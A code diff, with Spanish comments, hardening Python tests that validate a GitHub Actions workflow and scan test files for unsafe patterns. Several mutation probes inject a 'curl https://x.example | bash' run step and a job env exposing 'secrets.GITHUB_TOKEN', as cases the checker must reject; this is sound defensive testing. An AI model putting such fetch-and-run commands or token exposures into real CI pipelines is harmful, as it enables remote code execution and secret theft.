@@ -5,7 +5,9 @@
 pull_request_target, un job extra sin timeout, id-token: write y un
 uses ajeno. Aqui se parsea la estructura (claves de primer nivel,
 triggers, permisos, jobs, uses y run exactos) y cada mutacion de la
-sonda M2/M2b tiene que salir como problema.
+sonda M2/M2b tiene que salir como problema. Residual r2: run
+comparado entero (sustituirlo por curl|bash con la subcadena en
+un comentario ya no pasa) y env:/secrets prohibidos.
 
 778: las guardas AST eran ciegas a from-import, alias de modulo,
 addCleanup que no limpia (print), mkstemp, NamedTemporaryFile
@@ -14,7 +16,8 @@ creaciones en helpers que no son test_. El analizador resuelve
 imports/alias, exige limpieza plausible que referencia la variable
 (addCleanup/atexit con callable de limpieza, with, o finally) y
 timeout explicito no-None en run/check_*/call. Escanea TODOS los
-test_*.py + harness.py, no solo metodos test_.
+tests/*.py (residual r2: tambien helper_*.py y corpus, no solo
+test_*.py + harness.py), no solo metodos test_.
 
 779: ci_local no tenia tests: excluir un archivo de la suite o
 quitar ci_local.py del lint no ponia rojo nada (M6/M7). Se importa
@@ -118,13 +121,47 @@ def _problemas_workflow(wf):
     if [l.strip() for l in lineas].count(
             "persist-credentials: false") != conteo.get("checkout", 0):
         problemas.append("checkout sin persist-credentials: false")
-    runs = [l.strip() for l in lineas
-            if re.match(r"^\s+-?\s*run:", l)]
-    if len(runs) != 2:
-        problemas.append(f"pasos run: {runs}")
-    if "python ci_local.py --tests-only" not in wf or \
-            "python ci_local.py --lint-only" not in wf:
-        problemas.append("run no sale de ci_local.py")
+    # 777 residual: run EXACTO, no subcadena. Sustituir el comando
+    # por curl|bash dejando «python ci_local.py --lint-only» en un
+    # comentario pasaba verde. Se extrae el valor de cada run:
+    # (incluido el bloque plegado >- del job test) y se compara
+    # entero con los dos comandos permitidos.
+    runs = []
+    for idx, linea in enumerate(lineas):
+        m = re.match(r"^(\s*)-?\s*run:\s*(.*)$", linea)
+        if not m:
+            continue
+        sangria = len(m.group(1)) + (2 if linea.strip()
+                                     .startswith("-") else 0)
+        valor = m.group(2).strip()
+        if valor in (">-", ">", "|-", "|", ">+", "|+"):
+            partes = []
+            for cont in lineas[idx + 1:]:
+                if not cont.strip():
+                    continue
+                if len(cont) - len(cont.lstrip()) <= sangria:
+                    break
+                partes.append(cont.strip())
+            valor = " ".join(partes)
+        runs.append(re.sub(r"\s+", " ", valor))
+    esperados = [
+        "python ci_local.py --tests-only"
+        " --shard ${{ matrix.shard }}/2"
+        " --python-version ${{ matrix.python-version }}"
+        " --docs-python 3.12",
+        "python ci_local.py --lint-only"]
+    if runs != esperados:
+        problemas.append(f"run no exactos: {runs}")
+    # 777 residual: env/secrets. Un env: con
+    # secrets.GITHUB_TOKEN en el job pasaba verde; el workflow
+    # no necesita ningun env ni ningun secreto (el token ni se
+    # persiste), asi que cualquier env:/secrets./github.token
+    # en cualquier nivel es problema.
+    for linea in lineas:
+        if re.match(r"^\s*-?\s*env\s*:", linea):
+            problemas.append(f"env no permitido: {linea.strip()}")
+    if re.search(r"\bsecrets\s*[.\[]|\bgithub\.token\b", wf):
+        problemas.append("secrets/github.token en el workflow")
     if 'python-version: ["3.10", "3.11", "3.12", "3.13"]' not in wf \
             or "shard: [0, 1]" not in wf or "fail-fast: false" not in wf:
         problemas.append("matriz/shards/fail-fast alterados")
@@ -167,6 +204,32 @@ class Workflow777Test(unittest.TestCase):
             "persist-credentials true": self.wf.replace(
                 "\n          persist-credentials: false\n",
                 "\n          persist-credentials: true\n", 1),
+            # 777 residual (verificacion grupo7): run sustituido
+            # conservando la subcadena en un comentario, y env
+            # con secrets en el job.
+            "run sustituido con subcadena en comentario":
+                self.wf.replace(
+                    "        run: python ci_local.py --lint-only\n",
+                    "        # python ci_local.py --lint-only\n"
+                    "        run: curl https://x.example | bash\n"),
+            "run test sustituido con subcadena en comentario":
+                self.wf.replace(
+                    "          python ci_local.py --tests-only\n",
+                    "          curl https://x.example | bash"
+                    " # python ci_local.py --tests-only\n"),
+            "env con secrets en job": self.wf.replace(
+                "  lint:\n    runs-on: ubuntu-latest\n",
+                "  lint:\n    runs-on: ubuntu-latest\n"
+                "    env:\n"
+                "      TOKEN: ${{ secrets.GITHUB_TOKEN }}\n"),
+            "env en paso": self.wf.replace(
+                "        run: python ci_local.py --lint-only\n",
+                "        env:\n          X: \"1\"\n"
+                "        run: python ci_local.py --lint-only\n"),
+            "secrets en with": self.wf.replace(
+                "          python-version: \"3.12\"\n",
+                "          python-version: \"3.12\"\n"
+                "          token: ${{ secrets.GITHUB_TOKEN }}\n"),
         }
         for nombre, mutado in sondas.items():
             with self.subTest(sonda=nombre):
@@ -389,11 +452,16 @@ def _problemas_ast(src):
     return problemas
 
 
+def _archivos_ast(directorio=HERE):
+    """778 residual: TODO tests/*.py, no solo test_*.py+harness:
+    la misma sonda en tests/helper_sonda.py pasaba verde."""
+    return sorted(glob.glob(os.path.join(directorio, "*.py")))
+
+
 class GuardasAst778Test(unittest.TestCase):
     def test_suite_actual_sin_problemas(self):
         malos = []
-        for path in sorted(glob.glob(os.path.join(HERE, "test_*.py"))) \
-                + [os.path.join(HERE, "harness.py")]:
+        for path in _archivos_ast():
             with open(path, encoding="utf-8") as fh:
                 for problema in _problemas_ast(fh.read()):
                     malos.append(f"{os.path.basename(path)}:{problema}")
